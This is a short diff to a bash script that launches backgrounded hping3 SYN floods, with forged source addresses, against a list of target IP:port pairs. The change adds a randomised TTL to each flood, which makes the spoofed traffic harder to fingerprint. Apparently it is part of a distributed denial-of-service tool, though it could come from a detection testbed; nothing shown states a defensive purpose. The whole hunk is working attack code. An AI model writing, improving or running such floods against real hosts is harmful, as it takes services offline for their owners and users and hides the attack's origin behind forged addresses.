@@ -26,7 +26,8 @@ for src in "${SOURCES[@]}"; do
     target="${TARGETS[$((i % ${#TARGETS[@]}))]}"
     dst_ip="${target%%:*}"
     dst_port="${target##*:}"
-    hping3 -S -p "$dst_port" -a "$src" --flood "$dst_ip" > "/tmp/concentrated_${src}.log" 2>&1 &
+    ttl=$(( RANDOM % 64 + 40 ))
+    hping3 -S -p "$dst_port" -a "$src" --ttl "$ttl" --flood "$dst_ip" > "/tmp/concentrated_${src}.log" 2>&1 &
     PIDS+=($!)
     i=$((i + 1))
 done
